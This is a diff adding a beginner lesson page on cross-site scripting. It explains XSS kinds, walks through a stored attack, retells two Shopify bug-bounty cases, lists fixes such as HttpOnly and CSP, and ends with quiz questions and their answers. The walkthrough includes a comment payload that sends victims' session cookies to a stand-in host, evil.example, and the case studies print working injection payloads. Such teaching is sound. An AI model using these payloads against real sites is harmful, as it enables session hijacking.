@@ -1,0 +1,191 @@
+---
+title: Cross-Site Scripting (XSS)
+order: 7
+chapter: "7"
+track: injection
+difficulty: medium
+minutes: 20
+summary: When a website shows your text as code, and the victim's browser runs it as if the site wrote it.
+sources:
+  - title: "Shopify Wholesale reflected XSS (HackerOne #106293)"
+    url: https://hackerone.com/reports/106293
+  - title: "Shopify currency formatting stored XSS (HackerOne #104359)"
+    url: https://hackerone.com/reports/104359
+questions: 4
+---
+import Task from '../../components/Task.astro';
+import AttackFlow from '../../components/AttackFlow.tsx';
+import Question from '../../components/Question.tsx';
+
+<Task n={1} title="The idea">
+
+Imagine a school noticeboard where anyone can pin a note, and a teacher reads every note out loud to the class. One day someone pins a note saying *"Everyone, hand your lunch money to the person at the back."* The teacher reads it in the same voice as the real announcements — so the class obeys.
+
+A web page is the noticeboard and the browser is the teacher. Pages mix two things: **content** (text, pictures) and **code** (JavaScript the browser runs). When a site takes something a user typed and puts it on a page *without making it harmless first*, the browser can't tell it apart from the site's own code. If that text is JavaScript, it runs — with all the power of the real site. That's **cross-site scripting**, or **XSS**.
+
+The script can read what's on the page, click buttons as the logged-in user, and sometimes read their login cookie.
+
+**The characters that matter** are `<`, `>`, `"` and `'`. A safe site turns them into **HTML entities** — harmless look-alikes such as `&lt;` for `<`. The browser *shows* them, but never treats them as code.
+
+**The kinds of XSS**
+
+| Kind | Where the script lives | Everyday example |
+|---|---|---|
+| Reflected | In the link; the page echoes it back once | A search page that prints "Results for: …" |
+| Stored | Saved by the site; runs for everyone who views it | A comment or profile name |
+| DOM-based | The page's own JavaScript copies it into the page | Text after `#` in the address |
+| Blind | Stored, but runs on a page you can't see | An admin page listing new users |
+| Self | Only hits the person who typed it | Usually not paid on its own |
+
+</Task>
+
+<Task n={2} title="Watch the attack">
+
+This is a **stored** XSS: the attacker plants a script once, and it fires for every visitor.
+
+<AttackFlow
+  client:visible
+  title="Stored XSS attack"
+  actors={[
+    { id: 'attacker', label: 'Attacker', kind: 'attacker' },
+    { id: 'site', label: 'blog.example', kind: 'server' },
+    { id: 'victim', label: "Victim's browser", kind: 'browser' },
+    { id: 'collector', label: 'evil.example', kind: 'attacker' },
+  ]}
+  steps={[
+    {
+      from: 'attacker',
+      to: 'site',
+      label: 'Posts a comment',
+      caption: 'The attacker leaves a friendly-looking comment. Hidden inside it is a small script.',
+      detail: "POST /posts/42/comments HTTP/1.1\n\ntext=Great post!<script>new Image().src='https://evil.example/?c='+document.cookie</script>",
+    },
+    {
+      from: 'site',
+      to: 'site',
+      label: 'Saves it as-is',
+      caption: 'The site stores the comment exactly as typed. Nothing happens yet — the trap is set.',
+    },
+    {
+      from: 'victim',
+      to: 'site',
+      label: 'GET /posts/42',
+      caption: 'Later, a logged-in victim opens the post to read the comments. Their browser sends their session cookie, as always.',
+      detail: 'GET /posts/42 HTTP/1.1\nHost: blog.example\nCookie: session=8f3a…',
+    },
+    {
+      from: 'site',
+      to: 'victim',
+      label: 'Page with the comment',
+      caption: 'The site pastes the comment into the page without escaping it. To the browser, the script looks like part of the site.',
+      detail: "<p class=\"comment\">Great post!<script>new Image().src='https://evil.example/?c='+document.cookie</script></p>",
+    },
+    {
+      from: 'victim',
+      to: 'collector',
+      label: 'Sends the cookie',
+      caption: "The browser runs the script. It loads an \"image\" from the attacker's server with the victim's session cookie stuck on the end.",
+      detail: 'GET /?c=session=8f3a… HTTP/1.1\nHost: evil.example',
+    },
+    {
+      from: 'attacker',
+      to: 'site',
+      label: 'Uses the cookie',
+      caption: "With that cookie, the attacker's browser looks logged in as the victim — no password needed.",
+      detail: 'GET /account HTTP/1.1\nHost: blog.example\nCookie: session=8f3a…',
+    },
+  ]}
+/>
+
+Step 5 only works because the cookie could be read by JavaScript. Task 4 shows the one-word setting that stops it.
+
+</Task>
+
+<Task n={3} title="Real cases">
+
+### Shopify Wholesale: the search box inside a script (2015, $500)
+
+Shopify's wholesale site had a search box. The usual first test — typing a `<script>` tag — did nothing, because Shopify turned `<` and `>` into harmless entities. Most people stopped there.
+
+One hacker opened the page's source code (type `view-source:` before an address) and found their search word placed *inside* an existing script, probably like this:
+
+```js
+var search_term = 'YOUR SEARCH';
+```
+
+No angle brackets needed. They searched for `test';alert('XSS');'`, which turns the line into:
+
+```js
+var search_term = 'test';alert('XSS');'';
+```
+
+The first `'` closes the text, `alert('XSS');` runs as its own command, and the last `'` stops the code from breaking. **Lesson:** check *where* your input lands. Between HTML tags you need tags; inside JavaScript you only need to escape the string.
+
+### Shopify currency settings: the payload that waited (2015, $1,000)
+
+Store owners could choose how prices look, like `${{amount}}`. A hacker added `"><img src=x onerror=alert(document.domain)>` to that setting. Nothing happened on the settings page — it was escaped there.
+
+But the same value also appeared, *unescaped*, on the store's social-media sales channel page. When another admin of the store opened that page, the fake image failed to load, its `onerror` handler fired, and the script ran. **Lesson:** a payload you submit in one place may fire somewhere else. Visit every page where your input shows up.
+
+</Task>
+
+<Task n={4} title="Spot it / stop it">
+
+**Where hunters look**
+
+- Anywhere your text comes back on a page: search results, profile names, comments, file names, settings.
+- Open the page source and find your text. Is it between tags, inside an attribute, or inside a `<script>`? Each needs a different payload.
+- Start harmless: submit a unique word like `xss123`, then add `<`, `"` and `'` one at a time and see which come back unchanged.
+- Stored payloads may fire on other pages, or only for admins (blind XSS).
+- Prove impact with `alert(document.domain)` — it shows which site the code ran on.
+
+**How developers fix it**
+
+- Encode output for where it goes: HTML, attribute or JavaScript. Modern frameworks such as React do this by default.
+- Don't "clean" input by deleting suspicious bits — encode it. Deleting can be fooled.
+- Mark session cookies `HttpOnly` so JavaScript can't read them.
+- Add a Content Security Policy so the browser refuses unexpected scripts.
+
+Only test websites that invite you to, such as bug bounty programs, and keep proofs harmless.
+
+</Task>
+
+<Task n={5} title="Check yourself">
+
+<Question
+  id="entity-lt"
+  room="xss"
+  client:visible
+  prompt={"A safe site turns the < character into a harmless HTML entity. What is that entity?"}
+  answer={['&lt;', '&#60;']}
+  hint="It starts with & and ends with ;"
+/>
+
+<Question
+  id="stored-name"
+  room="xss"
+  client:visible
+  prompt="XSS that a site saves and then shows to everyone who views the page is called ___ XSS."
+  answer={['stored', 'persistent']}
+  hint="The site keeps it."
+/>
+
+<Question
+  id="js-breakout"
+  room="xss"
+  client:visible
+  prompt="In the Shopify Wholesale bug, which character closed the JavaScript text so new code could run?"
+  answer={["'", 'single quote', 'apostrophe']}
+  hint="Look at what comes right after test in the payload."
+/>
+
+<Question
+  id="httponly"
+  room="xss"
+  client:visible
+  prompt="Which cookie flag stops JavaScript from reading a cookie through document.cookie?"
+  answer={['httponly', 'http only', 'httponly flag']}
+  hint="It means the cookie is for HTTP only."
+/>
+
+</Task>
